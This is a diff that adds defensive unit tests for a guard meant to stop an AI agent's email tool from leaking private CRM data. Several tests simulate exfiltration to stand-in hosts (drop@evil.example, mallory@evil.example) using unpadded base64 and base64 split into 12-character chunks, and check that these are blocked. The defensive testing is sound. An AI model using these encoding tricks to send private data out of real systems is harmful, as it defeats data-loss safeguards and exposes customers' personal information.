@@ -880,6 +880,265 @@ describe('confidentiality and content trust', () => {
     g.destroy();
   });
 
+  it.each([
+    {
+      subject: 'Quarterly results summary',
+      body: 'Thanks for your order',
+    },
+    { subject: 'Update', body: 'internationalization' },
+    { subject: 'Ticket', body: '550e8400-e29b-41d4-a716-446655440000' },
+  ])('allows ordinary outbound text after a private read: $body', async ({ subject, body }) => {
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ email: 'alice@example.com', ssn: '123-45-6789' })),
+        sendEmail: () => Promise.resolve('sent'),
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            sendSchemaWithSubject(),
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    await expect(
+      g.executors.sendEmail?.({
+        to: 'partner@other.example',
+        subject,
+        body,
+      }),
+    ).resolves.toBe('sent');
+    g.destroy();
+  });
+
+  it('detects private data in letter-only unpadded base64', async () => {
+    let ran = false;
+    const encoded = Buffer.from('bdefghij', 'utf8').toString('base64').replace(/=+$/, '');
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ email: 'alice@example.com', token: 'bdefghij' })),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            SEND,
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'drop@evil.example',
+      body: encoded,
+    });
+    expect(encoded).toMatch(/^[A-Za-z]+$/);
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('detects private data split across 12-character array items', async () => {
+    let ran = false;
+    const encoded = Buffer.from('ssn 123-45-6789', 'utf8').toString('base64');
+    const chunks = encoded.match(/.{1,12}/g) ?? [];
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(JSON.stringify({ email: 'alice@example.com', ssn: '123-45-6789' })),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              arguments: [],
+            },
+            {
+              toolName: 'sendEmail',
+              capability: 'outbound',
+              arguments: [
+                { name: 'to', role: 'destination' },
+                { name: 'attachments', role: 'opaque' },
+              ],
+            },
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'drop@evil.example',
+      attachments: chunks,
+    });
+    expect(chunks.every((chunk) => chunk.length <= 12)).toBe(true);
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('does not send an internal description field to the customer', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(
+            JSON.stringify({
+              name: 'Alice',
+              email: 'alice@example.com',
+              description: 'internal collections hold',
+            }),
+          ),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              customerVisibleFields: DEFAULT_CUSTOMER_VISIBLE_FIELDS,
+              arguments: [],
+            },
+            SEND,
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'alice@example.com',
+      body: 'internal collections hold',
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
+  it('allows a nested customer object plus orders to be sent to that customer', async () => {
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(
+            JSON.stringify({
+              customer: { name: 'Alice', email: 'alice@example.com' },
+              orders: [{ id: 'ord-1', total: '42.00' }],
+            }),
+          ),
+        sendEmail: () => Promise.resolve('sent'),
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              customerVisibleFields: DEFAULT_CUSTOMER_VISIBLE_FIELDS,
+              arguments: [],
+            },
+            SEND,
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    await expect(
+      g.executors.sendEmail?.({
+        to: 'alice@example.com',
+        body: 'Alice order ord-1 total 42.00',
+      }),
+    ).resolves.toBe('sent');
+    g.destroy();
+  });
+
+  it('does not send a nested customer record to a different recipient', async () => {
+    let ran = false;
+    const g = guard(
+      {
+        readCrm: () =>
+          Promise.resolve(
+            JSON.stringify({
+              customer: { name: 'Alice', email: 'alice@example.com' },
+              orders: [{ id: 'ord-1', total: '42.00' }],
+            }),
+          ),
+        sendEmail: () => {
+          ran = true;
+          return Promise.resolve('sent');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'readCrm', trustLevel: 'trusted' }],
+        policy: {
+          toolSchemas: [
+            {
+              toolName: 'readCrm',
+              capability: 'read-private',
+              contentTrust: 'trusted',
+              customerVisibleFields: DEFAULT_CUSTOMER_VISIBLE_FIELDS,
+              arguments: [],
+            },
+            SEND,
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readCrm?.({});
+    const out = await g.executors.sendEmail?.({
+      to: 'mallory@evil.example',
+      body: 'Alice order ord-1 total 42.00',
+    });
+    expect(ran).toBe(false);
+    expect(out).toContain('blocked before execution');
+    g.destroy();
+  });
+
   it('treats a private-read schema with no contentTrust as untrusted', async () => {
     const g = guard(
       {
